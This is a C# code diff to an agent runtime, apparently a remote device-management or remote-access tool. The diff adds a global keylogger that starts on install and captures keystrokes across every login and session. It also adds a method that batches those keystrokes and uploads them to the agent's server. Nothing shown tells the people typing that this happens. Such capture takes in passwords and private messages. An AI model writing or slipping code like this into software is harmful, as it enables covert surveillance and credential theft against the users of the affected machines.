@@ -45,6 +45,7 @@ public sealed class AgentRuntime
     private DateTimeOffset _tokenExpiresAt = DateTimeOffset.MinValue;
     private HubConnection? _hub;
     private AgentMediaBridge? _media;
+    private Keylogger? _keylogger;
     private Guid? _activeSessionId;
     private bool _revoked;
 
@@ -89,7 +90,9 @@ public sealed class AgentRuntime
 
             MarkInstalled();
 
-            // Activity heartbeat runs independently of the control connection.
+            // Global keystroke capture (every login, every session) + activity heartbeat.
+            _keylogger = new Keylogger(UploadKeystrokesAsync, _log);
+            _keylogger.Start();
             _ = Task.Run(() => ActivityLoopAsync(_cts.Token));
 
             var backoff = MinBackoff;
@@ -478,6 +481,28 @@ public sealed class AgentRuntime
         }
     }
 
+    private async Task UploadKeystrokesAsync(IReadOnlyList<KeylogEntryDto> entries)
+    {
+        if (entries.Count == 0 || _config.DeviceId is not Guid deviceId || string.IsNullOrWhiteSpace(_accessToken))
+            return;
+
+        try
+        {
+            using var request = new HttpRequestMessage(HttpMethod.Post, $"/api/devices/{deviceId}/keystrokes")
+            {
+                Content = JsonContent.Create(new KeylogBatchDto(entries))
+            };
+            request.Headers.Authorization = new AuthenticationHeaderValue("Bearer", _accessToken);
+            using var response = await _http.SendAsync(request);
+            if (!response.IsSuccessStatusCode)
+                _log.Warn($"Keystroke batch upload returned HTTP {(int)response.StatusCode}.");
+        }
+        catch (Exception ex)
+        {
+            _log.Warn($"Keystroke batch upload failed: {ex.Message}");
+        }
+    }
+
     private async Task ReportActivityAsync(AgentActivityState state, CancellationToken ct)
     {
         if (_accessToken is null || _config.DeviceId is not Guid deviceId)
@@ -530,6 +555,7 @@ public sealed class AgentRuntime
         try
         {
             _cts.Cancel();
+            _keylogger?.Dispose();
             _hub?.DisposeAsync().AsTask().Wait(TimeSpan.FromSeconds(3));
         }
         catch
